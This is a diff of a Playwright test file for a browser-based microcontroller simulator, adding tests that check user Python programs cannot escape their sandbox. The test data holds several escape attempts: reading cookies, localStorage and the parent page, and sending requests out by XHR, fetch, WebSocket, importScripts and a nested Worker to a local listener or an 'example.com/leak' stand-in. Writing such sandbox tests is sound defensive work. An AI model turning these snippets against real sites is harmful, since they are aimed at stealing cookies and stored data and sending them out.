@@ -1,3 +1,6 @@
+import { readFileSync } from "node:fs";
+import { createServer } from "node:http";
+import type { AddressInfo } from "node:net";
 import { expect, test, type Page } from "@playwright/test";
 
 const state = (page: Page) => page.getByTestId("code-state");
@@ -108,32 +111,78 @@ test("an error shows its line, and the code is kept with the circuit", async ({ 
   await expect(state(page)).toHaveText("Not running");
 });
 
+/** A server that keeps what reaches it: every connection, also one that says nothing. */
+async function listener() {
+  const got: string[] = [];
+  const server = createServer((q, r) => {
+    got.push(q.url!);
+    r.setHeader("access-control-allow-origin", "*");
+    r.end("ok");
+  });
+  server.on("connection", () => got.push("connection"));
+  await new Promise<void>((r) => server.listen(0, "127.0.0.1", r));
+  return { got, at: `127.0.0.1:${(server.address() as AddressInfo).port}`, close: () => (server.closeAllConnections(), server.close()) };
+}
+/** The policy the live site sends with its pages; the test server sends none. */
+const POLICY = /^ {2}Content-Security-Policy: (.+)$/m.exec(readFileSync("public/_headers", "utf8"))![1];
+
 test("a program can't reach the site, its storage or the network", async ({ page }) => {
-  const asked: string[] = [];
+  const net = await listener();
   await open(page, "esp32-blink", true);
-  await write(
-    page,
-    [
-      "import js",
-      "def t(name, f):",
-      "    try: print(name, 'got', f())",
-      "    except BaseException as e: print(name, 'blocked', type(e).__name__)",
-      "t('storage', lambda: js.localStorage.length)",
-      "t('cookie', lambda: js.document.cookie)",
-      "t('db', lambda: js.indexedDB.open('x'))",
-      "t('xhr', lambda: (lambda x: (x.open('GET', 'https://example.com/leak', False), x.send(), x.status))(js.XMLHttpRequest.new()))",
-      "t('site', lambda: (lambda x: (x.open('GET', js.location.origin + '/api/config', False), x.send(), x.status))(js.XMLHttpRequest.new()))",
-      "t('import', lambda: js.importScripts('https://example.com/leak.js'))",
-      "print('origin', js.location.origin)",
-      "print('end')",
-    ].join("\n"),
-  );
-  page.on("request", (r) => asked.push(r.url()));
+  // what a page that isn't closed off sends does arrive
+  await page.evaluate((at) => fetch(`http://${at}/control`), net.at);
+  expect(net.got).toContain("/control");
+  net.got.length = 0;
+  const errors: string[] = [];
+  page.on("pageerror", (e) => errors.push(e.message));
+  const to = (path: string, scheme = "http") => `'${scheme}://${net.at}/${path}'`;
+  const xhr = (url: string) => `x = js.XMLHttpRequest.new(); x.open('GET', ${url}, False); x.send(); print('got', x.status)`;
+  // a program each: what the browser refuses with an exception ends it. "got" is what none may say
+  const tries = [
+    "print('got', js.localStorage.length)",
+    "print('got', js.document.cookie)",
+    "print('got', js.parent.document)",
+    "print('got', js.RTCPeerConnection)",
+    "js.indexedDB.open('x'); print('got')",
+    xhr(to("xhr")),
+    xhr("js.location.origin + '/api/config'"),
+    `js.importScripts(${to("import.js")}); print('got')`,
+    `js.fetch(${to("fetch")})`,
+    `js.WebSocket.new(${to("ws", "ws")})`,
+    `js.EventSource.new(${to("events")})`,
+    `js.FontFace.new('x', "url(http://${net.at}/font)").load()`,
+    `js.Worker.new(js.URL.createObjectURL(js.Blob.new(js.Array.of("fetch(${to("nested")}, { mode: 'no-cors' })"))))`,
+    "js.postMessage('open')",
+  ];
+  for (const [k, code] of tries.entries()) {
+    await write(page, `import js, time\nprint("try ${k};")\n${code}\ntime.sleep_ms(300)\n`);
+    await run(page);
+    await expect(output(page), code).toContainText(`try ${k};`);
+    await expect(state(page), code).toHaveText(/Finished|Stopped by an error/);
+    expect(await output(page).innerText(), code).not.toContain("got");
+  }
+  expect(net.got).toEqual([]);
+  // a page error would be the program's message upsetting the page around it
+  expect(errors.filter((e) => /DataClone|postMessage/.test(e))).toEqual([]);
+  net.close();
+});
+
+test("the frame a program runs in can't go to another site", async ({ page }) => {
+  const net = await listener();
+  await page.route("**/app?*", async (r) => {
+    const res = await r.fetch();
+    await r.fulfill({ response: res, headers: { ...res.headers(), "content-security-policy": POLICY } });
+  });
+  await open(page, "esp32-blink");
   await run(page);
-  await expect(state(page)).toHaveText(/Finished|Stopped by an error/);
-  const said = await output(page).innerText();
-  expect(said).not.toContain("got");
-  expect(asked.filter((u) => /example\.com|\/api\/config/.test(u))).toEqual([]);
+  await expect(state(page)).toHaveText("Running");
+  const frame = page.frames().find((f) => f.url().includes("/python-frame"))!;
+  // no program gets this far: it runs in a worker, which can't navigate. This is the wall behind that one
+  expect(await frame.evaluate(() => typeof RTCPeerConnection)).toBe("undefined");
+  await frame.evaluate((at) => void setTimeout(() => (location.href = `http://${at}/gone`)), net.at).catch(() => {});
+  await page.waitForTimeout(1500);
+  expect(net.got).toEqual([]);
+  net.close();
 });
 
 test("PWM drives a fan whose speed follows the knob, at real time", async ({ page }) => {
